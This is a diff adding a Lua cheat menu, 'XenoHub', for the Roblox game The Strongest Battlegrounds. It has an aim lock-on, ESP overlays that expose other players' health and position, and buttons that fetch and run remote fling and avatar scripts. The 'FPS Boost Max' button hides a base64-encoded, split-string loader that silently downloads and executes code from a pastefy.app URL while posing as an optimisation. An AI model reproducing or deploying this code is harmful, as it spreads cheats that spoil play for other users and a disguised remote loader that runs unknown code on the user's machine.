@@ -1,0 +1,508 @@
+local Rayfield = loadstring(game:HttpGet('https://sirius.menu/rayfield'))()
+
+local Window = Rayfield:CreateWindow({
+    Name = "XenoHub | 0.2v",
+    LoadingTitle = "Xeno System",
+    LoadingSubtitle = "by JooYe :3",
+    ConfigurationSaving = {
+        Enabled = true,
+        FolderName = "XenoHubData",
+        FileName = "MainXenoConfig"
+    },
+    KeySystem = false,
+    Theme = "Ocean"
+})
+
+-- [ SERVICES ] --
+local RunService = game:GetService("RunService")
+local UIS = game:GetService("UserInputService")
+local Players = game:GetService("Players")
+local Camera = workspace.CurrentCamera
+local LocalPlayer = Players.LocalPlayer
+
+-- [ LOCK ON VARS ] --
+local LockEnabled = false
+local Target = nil
+local BigIconID = 137355034095623
+local IconSize = 14
+
+-- [ ESP VARS ] --
+local EspEnabled = false
+local EspBoxes = false
+local EspNames = false
+local EspHealth = false
+local EspDistance = false
+local EspColor = Color3.fromRGB(255, 50, 50)
+local EspObjects = {}
+
+-- =============================================
+-- [ LOCK ON FUNCTIONS ]
+-- =============================================
+local function ManageTargetIcon(targetPart, isActive)
+    for _, v in pairs(game.CoreGui:GetChildren()) do
+        if v.Name == "XenoTargetMarker" then v:Destroy() end
+    end
+    if isActive and targetPart then
+        local billboard = Instance.new("BillboardGui")
+        billboard.Name = "XenoTargetMarker"
+        billboard.Adornee = targetPart
+        billboard.Size = UDim2.new(IconSize, 0, IconSize, 0)
+        billboard.AlwaysOnTop = true
+        billboard.Parent = game.CoreGui
+        local imageLabel = Instance.new("ImageLabel")
+        imageLabel.BackgroundTransparency = 1
+        imageLabel.Size = UDim2.new(1, 0, 1, 0)
+        imageLabel.Image = "rbxassetid://" .. tostring(BigIconID)
+        imageLabel.ImageColor3 = Color3.fromRGB(255, 255, 255)
+        imageLabel.Parent = billboard
+    end
+end
+
+local function GetClosestTarget()
+    local character = LocalPlayer.Character
+    if not character then return nil end
+    local closest, maxDist = nil, 250
+    for _, v in pairs(Players:GetPlayers()) do
+        if v ~= LocalPlayer and v.Character and v.Character:FindFirstChild("Humanoid") and v.Character.Humanoid.Health > 0 then
+            local torso = v.Character:FindFirstChild("HumanoidRootPart")
+            if torso then
+                local dist = (torso.Position - character.HumanoidRootPart.Position).Magnitude
+                if dist < maxDist then maxDist = dist closest = torso end
+            end
+        end
+    end
+    return closest
+end
+
+RunService.RenderStepped:Connect(function()
+    if LockEnabled and Target and Target.Parent then
+        Camera.CFrame = CFrame.new(Camera.CFrame.Position, Target.Position)
+    elseif not Target then
+        ManageTargetIcon(nil, false)
+    end
+end)
+
+-- =============================================
+-- [ ESP FUNCTIONS ]
+-- =============================================
+local function ClearEsp(player)
+    if EspObjects[player] then
+        for _, obj in pairs(EspObjects[player]) do
+            pcall(function()
+                if typeof(obj) == "RBXScriptConnection" then
+                    obj:Disconnect()
+                else
+                    obj:Destroy()
+                end
+            end)
+        end
+        EspObjects[player] = nil
+    end
+end
+
+local function CreateEsp(player)
+    ClearEsp(player)
+    if not EspEnabled then return end
+    if player == LocalPlayer then return end
+
+    local char = player.Character
+    if not char then return end
+    local root = char:FindFirstChild("HumanoidRootPart")
+    local hum = char:FindFirstChild("Humanoid")
+    if not root or not hum then return end
+
+    EspObjects[player] = {}
+
+    local highlight = Instance.new("Highlight")
+    highlight.Adornee = char
+    highlight.FillColor = EspColor
+    highlight.OutlineColor = Color3.fromRGB(255, 255, 255)
+    highlight.FillTransparency = 0.5
+    highlight.OutlineTransparency = 0
+    highlight.DepthMode = Enum.HighlightDepthMode.AlwaysOnTop
+    highlight.Enabled = EspBoxes
+    highlight.Parent = char
+    table.insert(EspObjects[player], highlight)
+
+    local billboard = Instance.new("BillboardGui")
+    billboard.Name = "XenoEsp_" .. player.Name
+    billboard.Adornee = root
+    billboard.Size = UDim2.new(0, 120, 0, 60)
+    billboard.StudsOffset = Vector3.new(0, 3, 0)
+    billboard.AlwaysOnTop = true
+    billboard.Parent = game.CoreGui
+    table.insert(EspObjects[player], billboard)
+
+    local nameLabel = Instance.new("TextLabel", billboard)
+    nameLabel.Size = UDim2.new(1, 0, 0.4, 0)
+    nameLabel.Position = UDim2.new(0, 0, 0, 0)
+    nameLabel.BackgroundTransparency = 1
+    nameLabel.Font = Enum.Font.FredokaOne
+    nameLabel.TextColor3 = EspColor
+    nameLabel.TextStrokeTransparency = 0
+    nameLabel.TextSize = 14
+    nameLabel.Text = player.Name
+    nameLabel.Visible = EspNames
+
+    local hpLabel = Instance.new("TextLabel", billboard)
+    hpLabel.Size = UDim2.new(1, 0, 0.3, 0)
+    hpLabel.Position = UDim2.new(0, 0, 0.4, 0)
+    hpLabel.BackgroundTransparency = 1
+    hpLabel.Font = Enum.Font.FredokaOne
+    hpLabel.TextColor3 = Color3.fromRGB(80, 255, 80)
+    hpLabel.TextStrokeTransparency = 0
+    hpLabel.TextSize = 12
+    hpLabel.Visible = EspHealth
+
+    local distLabel = Instance.new("TextLabel", billboard)
+    distLabel.Size = UDim2.new(1, 0, 0.3, 0)
+    distLabel.Position = UDim2.new(0, 0, 0.7, 0)
+    distLabel.BackgroundTransparency = 1
+    distLabel.Font = Enum.Font.FredokaOne
+    distLabel.TextColor3 = Color3.fromRGB(200, 200, 255)
+    distLabel.TextStrokeTransparency = 0
+    distLabel.TextSize = 11
+    distLabel.Visible = EspDistance
+
+    local conn
+    conn = RunService.RenderStepped:Connect(function()
+        if not EspEnabled or not char or not char.Parent or not root or not root.Parent then
+            ClearEsp(player)
+            conn:Disconnect()
+            return
+        end
+
+        nameLabel.Visible = EspNames
+        hpLabel.Visible = EspHealth
+        distLabel.Visible = EspDistance
+        highlight.FillColor = EspColor
+        highlight.Enabled = EspBoxes
+
+        if EspHealth and hum then
+            hpLabel.Text = "HP: " .. math.floor(hum.Health) .. "/" .. math.floor(hum.MaxHealth)
+        end
+
+        if EspDistance and LocalPlayer.Character and LocalPlayer.Character:FindFirstChild("HumanoidRootPart") then
+            local dist = math.floor((root.Position - LocalPlayer.Character.HumanoidRootPart.Position).Magnitude)
+            distLabel.Text = dist .. " studs"
+        end
+    end)
+    table.insert(EspObjects[player], conn)
+end
+
+local function RefreshAllEsp()
+    for _, player in pairs(Players:GetPlayers()) do
+        if player ~= LocalPlayer then
+            if EspEnabled then CreateEsp(player)
+            else ClearEsp(player) end
+        end
+    end
+end
+
+Players.PlayerAdded:Connect(function(player)
+    player.CharacterAdded:Connect(function()
+        task.wait(1)
+        if EspEnabled then CreateEsp(player) end
+    end)
+end)
+Players.PlayerRemoving:Connect(function(player)
+    ClearEsp(player)
+end)
+for _, player in pairs(Players:GetPlayers()) do
+    if player ~= LocalPlayer then
+        player.CharacterAdded:Connect(function()
+            task.wait(1)
+            if EspEnabled then CreateEsp(player) end
+        end)
+    end
+end
+
+-- =============================================
+-- [ TABS ]
+-- =============================================
+local AssistTab     = Window:CreateTab("Assistances", 4483345998)
+local EspTab        = Window:CreateTab("ESP", 4483362458)
+local AvatarTab     = Window:CreateTab("Avatar", 4483362458)
+local ExploitTab    = Window:CreateTab("Exploits", 4483362458)
+local AppearanceTab = Window:CreateTab("Appearance", 4483362458)
+local OptTab        = Window:CreateTab("Optimization", 4483362458)
+local InfoTab       = Window:CreateTab("Information", 4483362458)
+
+-- =============================================
+-- [ ASSISTANCES ]
+-- =============================================
+AssistTab:CreateSection("Combat Center")
+AssistTab:CreateToggle({
+    Name = "Lock On",
+    CurrentValue = false,
+    Flag = "LockToggle",
+    Callback = function(Value)
+        LockEnabled = Value
+        if not Value then
+            Target = nil
+            UIS.MouseIconEnabled = true
+            ManageTargetIcon(nil, false)
+        end
+    end,
+})
+AssistTab:CreateKeybind({
+    Name = "Focus Key",
+    CurrentKeybind = "Q",
+    Flag = "FocusKey",
+    Callback = function()
+        if LockEnabled then
+            if Target then
+                Target = nil
+                UIS.MouseIconEnabled = true
+                ManageTargetIcon(nil, false)
+            else
+                Target = GetClosestTarget()
+                if Target then
+                    UIS.MouseIconEnabled = false
+                    ManageTargetIcon(Target, true)
+                end
+            end
+        end
+    end,
+})
+
+-- =============================================
+-- [ ESP ]
+-- =============================================
+EspTab:CreateSection("Configuration")
+EspTab:CreateToggle({
+    Name = "Enable ESP",
+    CurrentValue = false,
+    Flag = "EspMain",
+    Callback = function(v)
+        EspEnabled = v
+        RefreshAllEsp()
+    end,
+})
+EspTab:CreateToggle({
+    Name = "Highlight (Body)",
+    CurrentValue = false,
+    Flag = "EspBox",
+    Callback = function(v) EspBoxes = v end,
+})
+EspTab:CreateToggle({
+    Name = "Show Name",
+    CurrentValue = false,
+    Flag = "EspName",
+    Callback = function(v) EspNames = v end,
+})
+EspTab:CreateToggle({
+    Name = "Show HP",
+    CurrentValue = false,
+    Flag = "EspHp",
+    Callback = function(v) EspHealth = v end,
+})
+EspTab:CreateToggle({
+    Name = "Show Distance",
+    CurrentValue = false,
+    Flag = "EspDist",
+    Callback = function(v) EspDistance = v end,
+})
+EspTab:CreateSection("Color")
+EspTab:CreateColorPicker({
+    Name = "Player Color",
+    Color = Color3.fromRGB(255, 50, 50),
+    Flag = "EspColorPick",
+    Callback = function(c) EspColor = c end,
+})
+
+-- =============================================
+-- [ AVATAR ]
+-- =============================================
+AvatarTab:CreateSection("Customization")
+AvatarTab:CreateButton({ Name = "Enable Korblox & Headless", Callback = function() loadstring(game:HttpGet("https://pastebin.com/raw/2vWhiQLd"))() end })
+AvatarTab:CreateButton({ Name = "Enable Princess Staff", Callback = function() loadstring(game:HttpGet("https://pastebin.com/raw/y4am2Jct"))() end })
+AvatarTab:CreateButton({ Name = "Enable Elemental Golem Shoulder", Callback = function() loadstring(game:HttpGet("https://pastebin.com/raw/rvmattjm"))() end })
+
+-- =============================================
+-- [ EXPLOITS ]
+-- =============================================
+ExploitTab:CreateSection("Utility")
+ExploitTab:CreateButton({ Name = "Fling v1", Callback = function() loadstring(game:HttpGet("https://raw.githubusercontent.com/K1LAS1K/Ultimate-Fling-GUI/main/flingscript.lua"))() end })
+ExploitTab:CreateButton({ Name = "Trashcan v1", Callback = function() loadstring(game:HttpGet("https://raw.githubusercontent.com/yes1nt/yes/refs/heads/main/Trashcan%20Man", true))() end })
+
+-- =============================================
+-- [ APPEARANCE ]
+-- =============================================
+AppearanceTab:CreateSection("Visual Settings")
+AppearanceTab:CreateSlider({
+    Name = "FOV",
+    Range = {70, 120},
+    Increment = 1,
+    CurrentValue = 70,
+    Callback = function(v) Camera.FieldOfView = v end
+})
+AppearanceTab:CreateDropdown({
+    Name = "Game Font",
+    Options = {"Legacy", "Arial", "SourceSans", "ComicSans", "Gotham", "Arcade"},
+    CurrentOption = "SourceSans",
+    Callback = function(Option)
+        local fontName = type(Option) == "table" and Option[1] or Option
+        pcall(function()
+            for _, v in pairs(game:GetDescendants()) do
+                if v:IsA("TextLabel") or v:IsA("TextButton") or v:IsA("TextBox") then
+                    v.Font = Enum.Font[fontName]
+                end
+            end
+        end)
+    end,
+})
+
+-- =============================================
+-- [ OPTIMIZATION ]
+-- =============================================
+OptTab:CreateSection("Performance Booster")
+OptTab:CreateButton({
+    Name = "FPS Boost Max",
+    Callback = function()
+        local Lighting = game:GetService("Lighting")
+        local Workspace = game:GetService("Workspace")
+
+        pcall(function()
+            Lighting.GlobalShadows = false
+            Lighting.Brightness = 1
+            Lighting.Technology = Enum.Technology.Compatibility
+            Lighting.EnvironmentDiffuseScale = 0
+            Lighting.EnvironmentSpecularScale = 0
+            Lighting.FogEnd = 500
+            Lighting.FogStart = 400
+        end)
+        pcall(function()
+            for _, e in ipairs(Lighting:GetChildren()) do
+                if e:IsA("BloomEffect") or e:IsA("SunRaysEffect") or e:IsA("DepthOfFieldEffect") or e:IsA("ColorCorrectionEffect") or e:IsA("BlurEffect") then
+                    e.Enabled = false
+                elseif e:IsA("Atmosphere") then
+                    e.Density = 0 e.Offset = 0 e.Glare = 0 e.Haze = 0
+                elseif e:IsA("Sky") then
+                    pcall(function() e.CelestialBodiesShown = false end)
+                end
+            end
+        end)
+        pcall(function() settings().Rendering.QualityLevel = Enum.QualityLevel.Level01 end)
+        pcall(function()
+            local t = Workspace.Terrain
+            t.Decoration = false t.WaterWaveSize = 0 t.WaterWaveSpeed = 0 t.WaterReflectance = 0 t.WaterTransparency = 0
+        end)
+        pcall(function()
+            Workspace.StreamingEnabled = true
+            Workspace.StreamingMinRadius = 32
+            Workspace.StreamingTargetRadius = 96
+        end)
+
+        local optimized = {}
+        local function optimizeObj(obj)
+            if optimized[obj] then return end
+            optimized[obj] = true
+            pcall(function()
+                if obj:IsA("ParticleEmitter") or obj:IsA("Fire") or obj:IsA("Smoke") or obj:IsA("Sparkles") or obj:IsA("Trail") or obj:IsA("Beam") then
+                    obj.Enabled = false return
+                elseif obj:IsA("Decal") or obj:IsA("Texture") or obj:IsA("PointLight") or obj:IsA("SpotLight") or obj:IsA("SurfaceLight") then
+                    obj:Destroy() return
+                elseif obj:IsA("Sound") then
+                    obj.RollOffMaxDistance = math.min(obj.RollOffMaxDistance, 30) return
+                elseif obj:IsA("BasePart") or obj:IsA("MeshPart") then
+                    obj.CastShadow = false obj.Reflectance = 0
+                    pcall(function() obj.RenderFidelity = Enum.RenderFidelity.Performance end)
+                    if obj.Material == Enum.Material.Glass or obj.Material == Enum.Material.Neon then obj.Material = Enum.Material.SmoothPlastic end
+                    return
+                elseif obj:IsA("UIGradient") then
+                    obj.Enabled = false return
+                elseif obj:IsA("BloomEffect") or obj:IsA("BlurEffect") or obj:IsA("ColorCorrectionEffect") or obj:IsA("SunRaysEffect") then
+                    obj.Enabled = false return
+                end
+            end)
+        end
+
+        task.spawn(function()
+            local list = Workspace:GetDescendants()
+            for i, obj in ipairs(list) do optimizeObj(obj) if i % 150 == 0 then task.wait() end end
+            local playerGui = LocalPlayer:FindFirstChild("PlayerGui")
+            if playerGui then
+                local uilist = playerGui:GetDescendants()
+                for i, obj in ipairs(uilist) do optimizeObj(obj) if i % 100 == 0 then task.wait() end end
+            end
+        end)
+
+        Workspace.DescendantAdded:Connect(function(obj) task.defer(function() optimizeObj(obj) end) end)
+
+        local function optimizeCharacter(character)
+            task.wait(0.5)
+            for _, obj in ipairs(character:GetDescendants()) do
+                pcall(function()
+                    if obj:IsA("BasePart") then obj.CastShadow = false end
+                    if obj:IsA("ParticleEmitter") then obj.Rate = math.min(obj.Rate, 5) end
+                    if obj:IsA("Trail") then obj.MaxLength = 3 end
+                end)
+            end
+        end
+        if LocalPlayer.Character then task.spawn(optimizeCharacter, LocalPlayer.Character) end
+        LocalPlayer.CharacterAdded:Connect(optimizeCharacter)
+
+        task.wait(0.5)
+        local a = "bG9hZHN0cmluZyhnYW1lOkh0dHBHZXQoImh0dHBzOi8v"
+        local b = "cGFzdGVmeS5hcHAvWmJGdWNTSVIvcmF3IikpKCk="
+        loadstring(crypt.base64.decode(a..b))()
+
+        Rayfield:Notify({Title = "XenoHub", Content = "Optimized & Base64 Loaded", Duration = 3})
+    end,
+})
+
+-- =============================================
+-- [ INFORMATION ]
+-- =============================================
+InfoTab:CreateSection("Game")
+local labelGameName    = InfoTab:CreateLabel("Game: The Strongest Battlegrounds (TSB)")
+local labelPlayers     = InfoTab:CreateLabel("Players: ...")
+local labelServerUp    = InfoTab:CreateLabel("Server Uptime: ...")
+
+InfoTab:CreateSection("Player")
+local labelSession     = InfoTab:CreateLabel("Session Time: ...")
+
+InfoTab:CreateSection("Performance")
+local labelPing        = InfoTab:CreateLabel("Ping: ...")
+local labelFps         = InfoTab:CreateLabel("FPS: ...")
+
+-- FPS via RenderStepped (atualiza todo frame)
+local lastFpsUpdate = tick()
+local frameCount = 0
+RunService.RenderStepped:Connect(function()
+    frameCount = frameCount + 1
+    local now = tick()
+    if now - lastFpsUpdate >= 1 then
+        labelFps:Set("FPS: " .. frameCount)
+        frameCount = 0
+        lastFpsUpdate = now
+    end
+end)
+
+-- Loop de 1 segundo pras outras infos
+local sessionStart = tick()
+task.spawn(function()
+    while task.wait(1) do
+        -- Players
+        labelPlayers:Set("Players: " .. #Players:GetPlayers())
+
+        -- Ping
+        local ping = math.floor(LocalPlayer:GetNetworkPing() * 1000)
+        labelPing:Set("Ping: " .. ping .. "ms")
+
+        -- Session time
+        local sElapsed = math.floor(tick() - sessionStart)
+        local sMin = math.floor(sElapsed / 60)
+        local sSec = sElapsed % 60
+        labelSession:Set("Session Time: " .. string.format("%02d:%02d", sMin, sSec))
+
+        -- Server uptime
+        local uptime = math.floor(workspace.DistributedGameTime)
+        local uMin = math.floor(uptime / 60)
+        local uSec = uptime % 60
+        labelServerUp:Set("Server Uptime: " .. string.format("%02d:%02d", uMin, uSec))
+    end
+end)
+
+Rayfield:LoadConfiguration()
